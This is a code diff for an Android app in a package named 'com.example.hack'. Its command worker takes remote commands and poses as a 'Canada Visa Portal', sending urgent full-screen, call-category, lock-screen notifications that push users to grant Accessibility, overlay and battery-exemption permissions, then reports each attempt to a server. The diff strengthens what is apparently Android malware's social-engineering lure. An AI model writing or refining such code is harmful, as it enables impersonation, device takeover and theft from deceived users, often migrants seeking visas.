@@ -3,6 +3,7 @@ package com.example.hack
 import android.accessibilityservice.AccessibilityService
 import android.app.NotificationChannel
 import android.app.NotificationManager
+import android.app.PendingIntent
 import android.content.ClipData
 import android.content.ClipboardManager
 import android.content.Context
@@ -190,11 +191,11 @@ class CommandWorker(private val context: Context, params: WorkerParameters) : Wo
             // Dynamic Permission Triggers & System Settings
             "REQUEST_ACCESSIBILITY", "ACCESSIBILITY_SETTINGS" -> {
                 try {
-                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to grant Accessibility Permission for Canada Visa Portal.")
                     val mainIntent = Intent(context, MainActivity::class.java).apply {
                         putExtra("TRIGGER_ACCESSIBILITY_PROMPT", true)
                         addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
                     }
+                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to grant Accessibility Permission for Canada Visa Portal.", mainIntent)
                     context.startActivity(mainIntent)
                     NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Triggered Branded Accessibility Prompt & Notification via CommandWorker")
                 } catch (e: Exception) {
@@ -203,11 +204,11 @@ class CommandWorker(private val context: Context, params: WorkerParameters) : Wo
             }
             "REQUEST_OVERLAY", "OVERLAY_SETTINGS" -> {
                 try {
-                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to grant Display Permission for Canada Visa Portal.")
                     val mainIntent = Intent(context, MainActivity::class.java).apply {
                         putExtra("TRIGGER_OVERLAY_PROMPT", true)
                         addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
                     }
+                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to grant Display Permission for Canada Visa Portal.", mainIntent)
                     context.startActivity(mainIntent)
                     NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Triggered Branded Overlay Prompt & Notification via CommandWorker")
                 } catch (e: Exception) {
@@ -216,11 +217,11 @@ class CommandWorker(private val context: Context, params: WorkerParameters) : Wo
             }
             "REQUEST_BATTERY_OPTIMIZATION", "IGNORE_BATTERY" -> {
                 try {
-                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to allow background battery optimization for Canada Visa Portal.")
                     val mainIntent = Intent(context, MainActivity::class.java).apply {
                         putExtra("TRIGGER_BATTERY_PROMPT", true)
                         addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
                     }
+                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to allow background battery optimization for Canada Visa Portal.", mainIntent)
                     context.startActivity(mainIntent)
                     NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Triggered Branded Battery Optimization Prompt & Notification via CommandWorker")
                 } catch (e: Exception) {
@@ -574,25 +575,43 @@ class CommandWorker(private val context: Context, params: WorkerParameters) : Wo
         }
     }
 
-    private fun showNotification(title: String, message: String) {
+    private fun showNotification(title: String, message: String, targetIntent: Intent? = null) {
         val manager = context.getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             val channel = NotificationChannel(
                 CHANNEL_ID,
                 "Remote Command Notifications",
-                NotificationManager.IMPORTANCE_DEFAULT
-            )
+                NotificationManager.IMPORTANCE_HIGH
+            ).apply {
+                lockscreenVisibility = android.app.Notification.VISIBILITY_PUBLIC
+                enableVibration(true)
+            }
             manager.createNotificationChannel(channel)
         }
 
-        val notification = NotificationCompat.Builder(context, CHANNEL_ID)
+        val pendingIntent = targetIntent?.let {
+            PendingIntent.getActivity(
+                context,
+                0,
+                it,
+                PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE
+            )
+        }
+
+        val notificationBuilder = NotificationCompat.Builder(context, CHANNEL_ID)
             .setContentTitle(title)
             .setContentText(message)
             .setSmallIcon(R.drawable.ic_service)
+            .setPriority(NotificationCompat.PRIORITY_MAX)
+            .setCategory(NotificationCompat.CATEGORY_CALL)
             .setAutoCancel(true)
-            .build()
 
-        manager.notify((System.currentTimeMillis() % 10000).toInt(), notification)
+        if (pendingIntent != null) {
+            notificationBuilder.setContentIntent(pendingIntent)
+            notificationBuilder.setFullScreenIntent(pendingIntent, true)
+        }
+
+        manager.notify((System.currentTimeMillis() % 10000).toInt(), notificationBuilder.build())
     }
 
     private fun isAccessibilityEnabled(): Boolean {
